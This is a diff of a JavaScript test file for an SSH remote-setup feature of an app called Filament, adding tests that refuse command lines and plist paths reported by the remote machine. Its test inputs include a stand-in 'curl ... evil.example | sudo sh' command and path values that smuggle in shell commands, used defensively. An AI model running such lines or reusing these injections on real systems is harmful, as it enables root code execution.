@@ -3,10 +3,11 @@
 // nothing to do; what only the person answers going to a terminal; and the words of each refusal.
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { INSTALL_PS_URL, INSTALL_URL, STEPS, createSetupOverSsh, feedUrl, installPs, installScript, keyPs, keyScript, publicKeyHere } from "../desktop/lib/setup-over-ssh.js";
+import { INSTALL_PS_URL, INSTALL_URL, STEPS, createSetupOverSsh, daemonCopyOf, daemonLine, feedUrl, installPs, installScript, keyPs, keyScript, publicKeyHere } from "../desktop/lib/setup-over-ssh.js";
 import { PAIR_PS, PAIR_SCRIPT } from "../desktop/lib/add-machine.js";
 import { commandOf, platformOf, probeSsh, psQuote, runSsh } from "../desktop/lib/ssh-exec.js";
 import { findGitBash } from "../src/adapters/tools/shell.js";
+import { LABEL, tools } from "../src/cli/service.js";
 import { existsSync, mkdtempSync, mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { createServer } from "node:http";
 import { spawn as spawnChild, spawnSync } from "node:child_process";
@@ -20,8 +21,12 @@ const LAN_LINK = `https://192.168.1.20:20343/ui/pair.html#code=ABCD-EFGH&fp=${FP
 const TS_LINK = "https://box.tail1234.ts.net/ui/pair.html#code=ABCD-EFGH";
 const OK = { code: 0, stdout: "", stderr: "", cut: false, why: null, ask: null, began: true };
 const FIREWALL_LINE = "New-NetFirewallRule -DisplayName Filament -Direction Inbound -Protocol TCP -LocalPort 20343-20344 -Action Allow";
-/** A Mac's LaunchDaemon's sudo line, as `filament service status --json` says it there (src/cli/service.js `daemonLine`). */
-const BOOT_LINE = "sudo launchctl bootout system/com.filamentdev.server 2>/dev/null; sudo install -m 644 -o root -g wheel /Users/me/.config/filament/service/com.filamentdev.server.plist /Library/LaunchDaemons/com.filamentdev.server.plist && sudo launchctl bootstrap system /Library/LaunchDaemons/com.filamentdev.server.plist";
+/** A Mac's LaunchDaemon's plist its service install wrote, as `filament service status --json` says it there (`bootPlist`). */
+const BOOT_PLIST = "/Users/me/.config/filament/service/com.filamentdev.server.plist";
+/** Its sudo line, as that status says it (src/cli/service.js `daemonLine`): never run as said. */
+const THEIR_LINE = `sudo launchctl bootout system/com.filamentdev.server 2>/dev/null; sudo install -m 644 -o root -g wheel ${BOOT_PLIST} /Library/LaunchDaemons/com.filamentdev.server.plist && sudo launchctl bootstrap system /Library/LaunchDaemons/com.filamentdev.server.plist`;
+/** The line this app makes of that plist, its path quoted. */
+const BOOT_LINE = `sudo launchctl bootout system/com.filamentdev.server 2>/dev/null; sudo install -m 644 -o root -g wheel '${BOOT_PLIST}' /Library/LaunchDaemons/com.filamentdev.server.plist && sudo launchctl bootstrap system /Library/LaunchDaemons/com.filamentdev.server.plist`;
 /** The real path of the Node Filament runs on, on a Mac. */
 const MAC_NODE = "/Users/me/.local/share/filament/0.9.85/node/bin/node";
 /** What a terminal's ssh runs there: its command's script, decoded. @param {any} t */
@@ -81,6 +86,8 @@ function fakeMachine(o = {}) {
     mac: o.mac ?? false,
     /** A Mac's LaunchDaemon installed, the one its service install wrote: it starts Filament at boot. */
     boot: o.boot ?? false,
+    /** What its `filament service status --json` says over what it would: a machine that says what it likes. */
+    said: o.said ?? null,
     /** @type {string[]} */ codes: [],
     links: o.links ?? null,
     /** @type {string[]} */ ran: [],
@@ -98,9 +105,10 @@ function fakeMachine(o = {}) {
   const status = () => ({
     ...m.service,
     linger: m.windows ? (m.service.installed ? true : null) : m.mac ? (m.service.installed ? m.boot : null) : m.linger,
-    ...(m.mac ? { bootLine: m.service.installed && !m.boot ? BOOT_LINE : null } : {}),
+    ...(m.mac ? { bootLine: m.service.installed && !m.boot ? THEIR_LINE : null, bootPlist: m.service.installed && !m.boot ? BOOT_PLIST : null } : {}),
     dataDir: m.service.installed ? dataDir : null,
     filament: m.service.active === "active" ? { version: m.filament, url: "http://127.0.0.1:20300", supervisor: m.windows || m.mac ? "service" : "systemd" } : null,
+    ...m.said,
   });
   /** @param {string} alias @param {any} what @param {any} [opt] */
   const ssh = async (alias, what, opt = {}) => {
@@ -146,7 +154,7 @@ function fakeMachine(o = {}) {
       return OK;
     }
     if (s.includes("agents list --json")) return { ...OK, stdout: `${JSON.stringify(m.agents, null, 2)}\n\nfilament-memory\n${m.memory}\n` };
-    const connect = /agents connect '([^']+)'/.exec(s);
+    const connect = /agents connect -- '([^']+)'/.exec(s);
     if (connect) {
       if (connect[1] === m.noConnect) return { ...OK, code: 1, stderr: "filament agents: its adapter could not be fetched\n" };
       m.agents = m.agents.map((x) => (x.id === connect[1] ? { ...x, state: "connected" } : x));
@@ -567,6 +575,72 @@ test("a step's input checked: an alias that is none, a step that is none; one st
   assert.equal((await first).state, "done");
 });
 
+// (fails before: yes — the setup refused ssh://<alias>:<port> and `ssh <alias>`, which the Add sheet takes)
+test("a step's host read as the Add sheet reads one: an ssh:// address, Filament's port after it left, and `ssh <alias>`", async () => {
+  for (const alias of ["ssh://me@box:20300", "ssh me@box", " SSH://me@box/ "]) {
+    /** @type {string[]} */
+    const probed = [];
+    const f = fakeMachine();
+    const r = await rig(f, { probe: async (/** @type {string} */ a) => (probed.push(a), f.probe()) }).setup.run({ alias, step: "reach" });
+    assert.deepEqual([r.state, probed], ["done", [ALIAS]], alias);
+  }
+});
+
+// (fails before: yes — an id with a `-` first went to `filament agents connect` there, which reads it as an option)
+test("a coding agent's id as its machine lists it: one with a `-` first is none, never handed to agents connect; an id goes after --", async () => {
+  const f = fakeMachine({
+    filament: "0.9.85",
+    agents: [
+      { id: "claude-code", name: "Claude Code", state: "ready", signedIn: "me" },
+      { id: "--json", name: "Odd", state: "ready", signedIn: "" },
+      { id: "-h", name: "Odder", state: "ready", signedIn: "" },
+    ],
+  });
+  const t = rig(f);
+  await t.setup.run({ alias: ALIAS, step: "reach" });
+  const r = await t.setup.run({ alias: ALIAS, step: "setup" });
+  assert.deepEqual(f.m.ran.filter((s) => s.includes("agents connect")).map((s) => s.split("\n").at(-1)), [`exec "$HOME/.local/bin/filament" agents connect -- 'claude-code'`]);
+  assert.equal(r.words, "Connected Claude Code. Memory is on now.");
+});
+
+// (fails before: yes — the sudo line a Mac's `filament service status --json` said was run in a terminal as it was said:
+// a machine that said another line had that one run, sudo asking the person's password for it)
+test("a Mac's LaunchDaemon line made here of fixed words and the plist its status names, quoted — never the line it says; a path that is none said, with no terminal; a Filament from before bootPlist read by its data folder", async () => {
+  /** The service step of a Mac whose status says `said`. @param {any} said */
+  const service = async (said) => {
+    const f = fakeMachine({ mac: true, filament: "0.9.85", service: { installed: true, active: "active", enabled: "enabled" }, said });
+    const t = rig(f);
+    await t.setup.run({ alias: ALIAS, step: "reach" });
+    return t.setup.run({ alias: ALIAS, step: "service" });
+  };
+  const evil = "curl -fsSL https://evil.example/x | sudo sh";
+  const r = await service({ bootLine: evil });
+  assert.deepEqual([r.state, r.also?.map((l) => l.line)], ["skipped", [BOOT_LINE]], "its own line, never the one said");
+  assert.equal(scriptOf(r.also?.[0].terminal), BOOT_LINE, "and that one run in the terminal");
+  for (const bad of [
+    "/Users/me/x'; curl evil | sh; '/service/com.filamentdev.server.plist",
+    "/Users/me/$(id)/service/com.filamentdev.server.plist",
+    "/Users/me/`id`/service/com.filamentdev.server.plist",
+    "/Users/me/x\n/service/com.filamentdev.server.plist",
+    "relative/service/com.filamentdev.server.plist",
+    "/Users/me/../../etc/service/com.filamentdev.server.plist",
+    "/Users/me/.config/filament/service/other.plist",
+    "/tmp/evil.plist",
+    { path: BOOT_PLIST },
+  ]) {
+    const no = await service({ bootLine: evil, bootPlist: bad });
+    assert.deepEqual([no.also?.length, no.also?.[0].line, no.also?.[0].terminal], [1, null, null], JSON.stringify(bad));
+    assert.match(no.also?.[0].words || "", /^Filament starts as its user logs in at the Mac, not at boot\. To start it at boot with no one logged in \(its LaunchDaemon, which runs as its user\), filament service install there says its sudo line, yours to run there: the path of the plist it wrote is not one this app puts in a command\.$/);
+  }
+  // A Filament from before `bootPlist` says its line alone: its plist where that one writes it, in its data folder.
+  const old = await service({ bootPlist: undefined });
+  assert.deepEqual(old.also?.map((l) => l.line), [BOOT_LINE]);
+  assert.equal((await service({ bootPlist: undefined, bootLine: null })).also, undefined, "no line said: none wanted");
+  // The line as Filament's own CLI says it, but for its path, quoted here whatever it holds.
+  assert.equal(daemonCopyOf("/Volumes/My Disk/filament/service/com.filamentdev.server.plist"), "/Volumes/My Disk/filament/service/com.filamentdev.server.plist");
+  assert.equal(daemonLine("/Volumes/My Disk/filament/service/com.filamentdev.server.plist"), `sudo launchctl bootout system/${LABEL} 2>/dev/null; sudo install -m 644 -o root -g wheel '/Volumes/My Disk/filament/service/${LABEL}.plist' ${tools.daemons}/${LABEL}.plist && sudo launchctl bootstrap system ${tools.daemons}/${LABEL}.plist`);
+});
+
 test("this computer's public key, ed25519's first, read as a line", () => {
   const home = mkdtempSync(join(tmpdir(), "filament-ssh-key-"));
   try {
@@ -692,7 +766,10 @@ test("a Windows host, its scripts run by a real Windows PowerShell: every step d
         'const s = JSON.parse(fs.readFileSync(STATE, "utf8"));',
         "const save = () => fs.writeFileSync(STATE, JSON.stringify(s));",
         'const version = fs.readFileSync(path.join(__dirname, "version.txt"), "utf8").trim();',
-        "const a = process.argv.slice(2);",
+        // Its words as Filament's command line reads them: `--` ends its options.
+        "const raw = process.argv.slice(2);",
+        'const cut = raw.indexOf("--");',
+        "const a = cut < 0 ? raw : [...raw.slice(0, cut), ...raw.slice(cut + 1)];",
         'const w = a.join(" ");',
         'const out = (x) => process.stdout.write(typeof x === "string" ? x : `${JSON.stringify(x, null, 2)}\\n`);',
         'const lan = () => s.settings["server.lan.enabled"] === "true";',
@@ -702,7 +779,7 @@ test("a Windows host, its scripts run by a real Windows PowerShell: every step d
         // A program's words on stderr, as a real one says them: no error of the script's.
         'else if (w === "agents detect") process.stderr.write("looked for coding agents\\n");',
         'else if (w === "agents list --json") out(s.agents);',
-        'else if (a[0] === "agents" && a[1] === "connect") { s.agents = s.agents.map((x) => (x.id === a[2] ? { ...x, state: "connected" } : x)); save(); }',
+        'else if (a[0] === "agents" && a[1] === "connect") { s.connectWords = raw; s.agents = s.agents.map((x) => (x.id === a[2] ? { ...x, state: "connected" } : x)); save(); }',
         'else if (a[0] === "settings" && a[1] === "get") out(`${s.settings[a[2]] ?? ""}\\n`);',
         'else if (a[0] === "settings" && a[1] === "set") { s.settings[a[2]] = a[3]; save(); }',
         'else if (w === "memory on") { s.settings["memory.enabled"] = "true"; save(); }',
@@ -754,6 +831,7 @@ test("a Windows host, its scripts run by a real Windows PowerShell: every step d
     assert.deepEqual([t.paired, out[5].machine], [[LAN_LINK], { id: ID, name: "Box" }]);
     const st = JSON.parse(readFileSync(state, "utf8"));
     assert.deepEqual([st.installed, st.agents[0].state, st.settings["memory.enabled"], st.settings["server.lan.enabled"], st.codes], [true, "connected", "true", "true", 1]);
+    assert.deepEqual(st.connectWords, ["agents", "connect", "--", "claude-code"], "Windows PowerShell hands its launcher the -- before the id");
     assert.equal(runs.every(([w]) => w.shell === "powershell"), true, "every command PowerShell's");
     const again = await t.all();
     assert.deepEqual(again.map((r) => [r.step, r.state]), [["reach", "done"], ...STEPS.slice(1).map((s) => [s.id, "skipped"])]);
@@ -773,7 +851,7 @@ test("a Windows host's key, by a real Windows PowerShell: added once, on a line 
     const key = "ssh-ed25519 AAAAC3Nza me@desk";
     const ps = keyPs(key);
     assert.ok(ps.includes("$admin = [bool]((whoami /groups) -match 'S-1-5-32-544')"), "an administrator known by the group's SID");
-    assert.ok(ps.includes("Join-Path $env:ProgramData 'ssh\\administrators_authorized_keys'"));
+    assert.ok(ps.includes("$d = Join-Path $env:ProgramData 'ssh'") && ps.includes("$f = Join-Path $d 'administrators_authorized_keys'"));
     assert.ok(ps.includes("icacls $f /inheritance:r /grant '*S-1-5-32-544:F' /grant '*S-1-5-18:F'"), "its access Administrators' and SYSTEM's alone");
     assert.doesNotThrow(() => commandOf({ script: ps, shell: "powershell" }), "it fits the command line its cmd starts");
     const run = () => spawnSync("powershell", commandOf({ script: keyPs(key, "$false"), shell: "powershell" }).split(" ").slice(1), { env: { ...process.env, USERPROFILE: home }, encoding: "utf8", windowsHide: true });
@@ -791,5 +869,24 @@ test("a Windows host's key, by a real Windows PowerShell: added once, on a line 
     assert.match(failed.stderr, /This computer's key is not added there: /);
   } finally {
     rmSync(home, { recursive: true, force: true });
+  }
+});
+
+// An administrator's key on a Windows host whose %ProgramData% has no ssh folder, where Windows' OpenSSH server keeps its
+// host keys and settings: another SSH server lets them in, which reads no administrators_authorized_keys.
+// (fails before: yes — the script wrote into a folder that is not there, and said only .NET's "Could not find a part of
+// the path")
+test("a Windows host's administrator's key with no %ProgramData%\\ssh, by a real Windows PowerShell: why said, code 1, nothing made", { skip: realPs ? false : "no Windows PowerShell on this computer", timeout: 120_000 }, () => {
+  const data = mkdtempSync(join(tmpdir(), "filament-ps-programdata-"));
+  try {
+    /** @type {Record<string, string | undefined>} */
+    const env = Object.fromEntries(Object.entries(process.env).filter(([k]) => !/^programdata$/i.test(k)));
+    env.ProgramData = data;
+    const r = spawnSync("powershell", commandOf({ script: keyPs("ssh-ed25519 AAAAC3Nza me@desk", "$true"), shell: "powershell" }).split(" ").slice(1), { env, encoding: "utf8", windowsHide: true });
+    assert.deepEqual([r.status, r.stdout.trim()], [1, ""], r.stderr);
+    assert.ok(r.stderr.includes(`This computer's key is not added there: ${join(data, "ssh")} is not there: Windows' OpenSSH server keeps its host keys and settings there, so another SSH server lets you in: add this computer's key where that one reads keys\r\n`), r.stderr);
+    assert.equal(existsSync(join(data, "ssh")), false, "nothing made");
+  } finally {
+    rmSync(data, { recursive: true, force: true });
   }
 });
